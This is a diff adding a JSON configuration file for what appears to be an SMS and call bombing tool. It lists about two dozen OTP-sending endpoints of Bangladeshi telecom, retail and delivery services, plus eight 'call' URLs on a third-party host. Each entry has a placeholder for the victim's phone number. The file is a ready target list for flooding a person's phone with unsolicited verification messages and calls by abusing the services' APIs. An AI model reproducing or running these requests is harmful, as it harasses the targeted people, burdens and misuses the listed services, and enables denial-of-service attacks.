@@ -1,0 +1,217 @@
+{
+  "sms": [
+    {
+      "name": "Robi OTP",
+      "method": "POST",
+      "url": "http://robi.api.bongobd.com/api/login/send-otp",
+      "body": "msisdn=88*****&operator=all",
+      "headers": {"Content-Type": "application/x-www-form-urlencoded"}
+    },
+    {
+      "name": "Shwapno",
+      "method": "GET",
+      "url": "https://www.shwapno.com/WebAPI/CRMActivation/Validate?Channel=W&otpCRMrequired=false&otpeCOMrequired=true&smssndcnt=8&otpBasedLogin=false&MobileNO=*****&countryPhoneCode=%2B88",
+      "headers": {}
+    },
+    {
+      "name": "Health Plus",
+      "method": "GET",
+      "url": "http://45.114.85.19:8080/v3/otp/send?msisdn=88*****",
+      "headers": {}
+    },
+    {
+      "name": "IQRA",
+      "method": "GET",
+      "url": "http://apibeta.iqra-live.com/api/v2/sent-otp/*****",
+      "headers": {"x-user-channel": "apps"}
+    },
+    {
+      "name": "Shajgoj",
+      "method": "POST",
+      "url": "https://shop.shajgoj.com/wp-admin/admin-ajax.php",
+      "body": "action=xoo_ml_login_with_otp&xoo-ml-phone-login=*****&xoo-ml-form-token=4840&xoo-ml-form-type=login_user_with_otp&redirect=%2Fmy-account%2F",
+      "headers": {"Content-Type": "application/x-www-form-urlencoded"}
+    },
+    {
+      "name": "KhaoDao",
+      "method": "POST",
+      "url": "https://api.eat-z.com/auth/customer/signin",
+      "body": "{\"username\":\"+88*****\"}",
+      "headers": {"Content-Type": "application/json"}
+    },
+    {
+      "name": "ALESHA_CARD",
+      "method": "POST",
+      "url": "https://aleshacard.com/api/register-otp?contact_no=*****",
+      "body": "",
+      "headers": {"Content-Type": "application/json"}
+    },
+    {
+      "name": "TheMallBD",
+      "method": "POST",
+      "url": "https://themallbd.com/api/auth/otp_login",
+      "body": "{\"phone_number\":\"+88*****\"}",
+      "headers": {"Content-Type": "application/json"}
+    },
+    {
+      "name": "Web Access",
+      "method": "POST",
+      "url": "http://27.131.15.19/lstyle/api/lsotprequest",
+      "body": "{\"shortcode\":\"2494905\",\"msisdn\":\"88*****\"}",
+      "headers": {"Content-Type": "application/json"}
+    },
+    {
+      "name": "Fundesh",
+      "method": "POST",
+      "url": "https://win.fundesh.com.bd/authSrv/auth/generateOtp",
+      "body": "{\"msisdn\":\"*****\",\"clientId\":\"d2c_client\"}",
+      "headers": {"Content-Type": "application/json"}
+    },
+    {
+      "name": "Circle RBI",
+      "method": "POST",
+      "url": "https://circle.robi.com.bd/mylife/appapi/appcall.php?op=getOTC&pin=13001&app_version=79&msisdn=88*****",
+      "body": "",
+      "headers": {"Content-Type": "application/json"}
+    },
+    {
+      "name": "Vestige",
+      "method": "POST",
+      "url": "http://vstg-gateway-prod-1532961163.ap-south-1.elb.amazonaws.com/notification/api/v1/send/otp/v3",
+      "body": "{\"mobileNumber\":\"88*****\",\"countryId\":22}",
+      "headers": {}
+    },
+    {
+      "name": "Binge Buzz",
+      "method": "POST",
+      "url": "https://ss.binge.buzz/otp/send/login",
+      "body": "phone=*****",
+      "headers": {"Content-Type": "application/x-www-form-urlencoded"}
+    },
+    {
+      "name": "Rokomari",
+      "method": "GET",
+      "url": "https://www.rokomari.com/otp/send?emailOrPhone=88*****&countryCode=BD",
+      "headers": {}
+    },
+    {
+      "name": "GP Web Login",
+      "method": "POST",
+      "url": "https://weblogin.grameenphone.com/backend/api/v1/otp",
+      "body": "{\"msisdn\":\"88*****\"}",
+      "headers": {"Content-Type": "application/json"}
+    },
+    {
+      "name": "Rabbit Hole",
+      "method": "POST",
+      "url": "https://apix.rabbitholebd.com/appv2/login/requestOTP",
+      "body": "{\"mobile\":\"+88*****\"}",
+      "headers": {"Content-Type": "application/json"}
+    },
+    {
+      "name": "Bikroy",
+      "method": "GET",
+      "url": "https://bikroy.com/data/phone_number_login/verifications/phone_login?phone=88*****",
+      "headers": {}
+    },
+    {
+      "name": "Swap BD",
+      "method": "POST",
+      "url": "https://api.swap.com.bd/api/v1/send-otp",
+      "body": "{\"phone\":\"*****\"}",
+      "headers": {"Content-Type": "application/json"}
+    },
+    {
+      "name": "Airtel BD",
+      "method": "POST",
+      "url": "https://api.bd.airtel.com/v1/account/login/otp",
+      "body": "{\"phone_number\":\"*****\"}",
+      "headers": {"Content-Type": "application/json"}
+    },
+    {
+      "name": "Coke Studio",
+      "method": "POST",
+      "url": "https://cokestudio23.sslwireless.com/api/store-and-send-otp",
+      "body": "{\"phone\":\"88*****\"}",
+      "headers": {"Content-Type": "application/json"}
+    },
+    {
+      "name": "Sheba XYZ",
+      "method": "POST",
+      "url": "https://api.sheba.xyz/v1/otp/send",
+      "body": "{\"phone\":\"+88*****\"}",
+      "headers": {"Content-Type": "application/json"}
+    },
+    {
+      "name": "Pathao",
+      "method": "POST",
+      "url": "https://api.pathao.com/v1/auth/otp/send",
+      "body": "{\"phone_number\":\"+88*****\"}",
+      "headers": {"Content-Type": "application/json"}
+    },
+    {
+      "name": "Shohoz BD",
+      "method": "POST",
+      "url": "https://webapi.shohoz.com/v1/otp/send",
+      "body": "{\"phone\":\"+88*****\"}",
+      "headers": {"Content-Type": "application/json"}
+    },
+    {
+      "name": "HungryNaki",
+      "method": "POST",
+      "url": "https://api.hungrynaki.com/api/v1/auth/send-otp",
+      "body": "{\"phone\":\"+88*****\"}",
+      "headers": {"Content-Type": "application/json"}
+    }
+  ],
+  "call": [
+    {
+      "name": "Call1",
+      "method": "GET",
+      "url": "https://api.blackfire-tools.xyz/call/bhaggo-reg.php?phone=*****",
+      "headers": {}
+    },
+    {
+      "name": "Call2",
+      "method": "GET",
+      "url": "https://api.blackfire-tools.xyz/call/crazy-forget.php?phone=*****",
+      "headers": {}
+    },
+    {
+      "name": "Call3",
+      "method": "GET",
+      "url": "https://api.blackfire-tools.xyz/call/crazy-reg.php?phone=*****",
+      "headers": {}
+    },
+    {
+      "name": "Call4",
+      "method": "GET",
+      "url": "https://api.blackfire-tools.xyz/call/krikaya-forget.php?phone=*****",
+      "headers": {}
+    },
+    {
+      "name": "Call5",
+      "method": "GET",
+      "url": "https://api.blackfire-tools.xyz/call/krikaya-reg.php?phone=*****",
+      "headers": {}
+    },
+    {
+      "name": "Call6",
+      "method": "GET",
+      "url": "https://api.blackfire-tools.xyz/call/nagad88-reg.php?phone=*****",
+      "headers": {}
+    },
+    {
+      "name": "Call7",
+      "method": "GET",
+      "url": "https://api.blackfire-tools.xyz/call/bkash-otp.php?phone=*****",
+      "headers": {}
+    },
+    {
+      "name": "Call8",
+      "method": "GET",
+      "url": "https://api.blackfire-tools.xyz/call/rocket-reg.php?phone=*****",
+      "headers": {}
+    }
+  ]
+}
